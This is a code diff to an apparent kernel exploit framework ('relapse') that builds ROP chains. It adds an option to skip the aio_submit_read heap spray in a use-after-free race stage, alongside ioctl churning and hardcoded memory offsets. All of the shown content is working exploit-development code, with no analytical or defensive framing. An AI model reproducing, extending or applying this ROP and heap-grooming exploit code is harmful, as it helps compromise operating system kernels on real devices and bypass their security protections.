@@ -377,8 +377,13 @@ class RelapseStageMixin:
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
         return r.build(auto_ending=False)
 
-    def stage_race_fire(self, group_count, uaf_only=False):
-        label = 'uaf_only' if uaf_only else 'full'
+    def stage_race_fire(self, group_count, uaf_only=False, skip_aio_spray=False):
+        if uaf_only:
+            label = 'uaf_only'
+        elif skip_aio_spray:
+            label = 'churn_only'
+        else:
+            label = 'full'
         print(f'[relapse] Stage: race_fire ({label})')
         r = self._new_rop()
         self._diag_marker(r, b'S:RACE_F')
@@ -401,13 +406,14 @@ class RelapseStageMixin:
         if not uaf_only:
             for _ in range(t['churn_after']):
                 r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
-            for i in range(t['sprays']):
-                r.align()
-                r.pop_rdi(nodes_buf); r.pop_rdx(3)
-                r.pop_rsi(n_reqs); r.pop_rcx(spray_ids + i * n_reqs * 4)
-                r.call_lk('aio_submit_read')
-                if i == 0:
-                    r.pop_rdi(S + 0x1F24); r.store()
+            if not skip_aio_spray:
+                for i in range(t['sprays']):
+                    r.align()
+                    r.pop_rdi(nodes_buf); r.pop_rdx(3)
+                    r.pop_rsi(n_reqs); r.pop_rcx(spray_ids + i * n_reqs * 4)
+                    r.call_lk('aio_submit_read')
+                    if i == 0:
+                        r.pop_rdi(S + 0x1F24); r.store()
         r.align()
         r.pop_rdi(group_ids_addr); r.pop_rdx(states_buf)
         r.pop_rsi(group_count)
